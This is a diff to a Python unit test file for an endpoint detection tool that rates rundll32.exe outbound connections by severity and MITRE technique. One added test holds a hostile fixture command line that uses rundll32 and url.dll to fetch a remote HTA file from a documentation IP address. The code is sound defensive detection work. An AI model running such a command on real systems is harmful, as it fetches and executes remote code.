@@ -295,11 +295,23 @@ class LolbinConnection(unittest.TestCase):                        # M8 (identity
             d[NET].append(_sock(4100, name, raddr, status=status, host=h))
         return d
 
-    def test_rundll32_with_an_outbound_public_connection_is_high(self):
+    def test_rundll32_with_an_outbound_public_connection_is_medium(self):
+        # A socket alone is medium: msbuild/certutil restoring packages hold one too.
         (f,) = [f for f in _fuse(self._data()) if f.title.startswith("rundll32.exe holds an outbound")]
-        self.assertEqual("high", f.severity)
+        self.assertEqual("medium", f.severity)
         self.assertIn("T1218", f.mitre)
         self.assertNotIn("C2", f.title)
+
+    def test_a_fetching_command_or_a_rare_destination_makes_it_high(self):
+        d = self._data()
+        d["Windows.System.Pslist"][0]["CommandLine"] = "rundll32.exe url.dll,OpenURL http://198.51.100.9/a.hta"
+        (f,) = [f for f in _fuse(d) if f.title.startswith("rundll32.exe holds an outbound")]
+        self.assertEqual("high", f.severity)
+        d = self._data()
+        d["Windows.System.Pslist"] += _fleet(12)          # one host of 12 reaches it: rare
+        (f,) = [f for f in _fuse(d) if f.title.startswith("rundll32.exe holds an outbound")]
+        self.assertEqual("high", f.severity)
+        self.assertIn("flagged", f.summary)
 
     def test_the_same_program_and_address_on_three_hosts_is_low(self):
         fs = [f for f in _fuse(self._data(hosts=(1, 2, 3)), floor="low") if "holds an outbound" in f.title]
